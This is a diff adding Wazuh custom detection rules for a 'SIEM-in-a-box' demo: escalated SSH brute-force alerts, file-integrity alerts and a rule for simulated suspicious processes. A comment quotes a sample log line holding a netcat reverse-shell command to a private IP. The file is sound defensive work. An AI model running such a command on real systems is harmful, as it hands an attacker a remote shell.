@@ -1,0 +1,84 @@
+<!--
+  SIEM-in-a-box custom rules.
+  Mounted into the manager at /var/ossec/etc/rules/local_rules.xml
+  (the <rule_dir>etc/rules</rule_dir> entry in ossec.conf loads this).
+
+  Custom rule IDs use the 100000+ range, which Wazuh reserves for user rules
+  so they never collide with the bundled ruleset.
+
+  These rules extend / sharpen the built-in detections that the attack
+  simulator triggers:
+    - sshd failed auth           -> built-in 5710, brute force 5712/5763
+    - file integrity change      -> built-in syscheck 550 (modified) / 554 (new)
+    - suspicious process exec    -> our decoder below (simulated via logger)
+-->
+
+<group name="siem_in_a_box,authentication_failed,">
+
+  <!-- Sharpen SSH brute force: raise the level and attach MITRE when the
+       built-in correlation rule 5763 (same source IP, many failures) fires. -->
+  <rule id="100001" level="12" frequency="6" timeframe="120">
+    <if_matched_sid>5763</if_matched_sid>
+    <same_source_ip />
+    <description>SIEM-in-a-box: SSH brute-force attack from $(srcip) (escalated)</description>
+    <mitre>
+      <id>T1110.001</id>
+    </mitre>
+    <group>authentication_failures,pci_dss_11.4,</group>
+  </rule>
+
+  <!-- Also fire a clear, named alert on a single simulated failed login so the
+       demo shows something immediately, before the brute-force threshold. -->
+  <rule id="100002" level="5">
+    <if_sid>5710</if_sid>
+    <description>SIEM-in-a-box: SSH authentication failure for $(dstuser) from $(srcip)</description>
+    <mitre>
+      <id>T1110.001</id>
+    </mitre>
+  </rule>
+
+</group>
+
+
+<group name="siem_in_a_box,syscheck,">
+
+  <!-- File integrity change inside the monitored simulation directory. -->
+  <rule id="100010" level="10">
+    <if_sid>550</if_sid>
+    <field name="file">/var/test-fim/</field>
+    <description>SIEM-in-a-box: monitored file modified: $(file)</description>
+    <mitre>
+      <id>T1565.001</id>
+    </mitre>
+    <group>syscheck_integrity_changed,</group>
+  </rule>
+
+  <rule id="100011" level="10">
+    <if_sid>554</if_sid>
+    <field name="file">/var/test-fim/</field>
+    <description>SIEM-in-a-box: new file created in monitored dir: $(file)</description>
+    <mitre>
+      <id>T1565.001</id>
+    </mitre>
+    <group>syscheck_new_entry,</group>
+  </rule>
+
+</group>
+
+
+<group name="siem_in_a_box,suspicious_process,">
+
+  <!-- Suspicious process execution. The simulator logs a line like:
+         SIMEVENT suspicious_process cmd="nc -e /bin/sh 10.0.0.9 4444" user=root
+       which is collected via <localfile> and decoded by local_decoder.xml. -->
+  <rule id="100020" level="12">
+    <decoded_as>siem_sim</decoded_as>
+    <field name="sim_type">suspicious_process</field>
+    <description>SIEM-in-a-box: suspicious process executed: $(sim_cmd)</description>
+    <mitre>
+      <id>T1059</id>
+    </mitre>
+    <group>attack_simulation,</group>
+  </rule>
+
+</group>
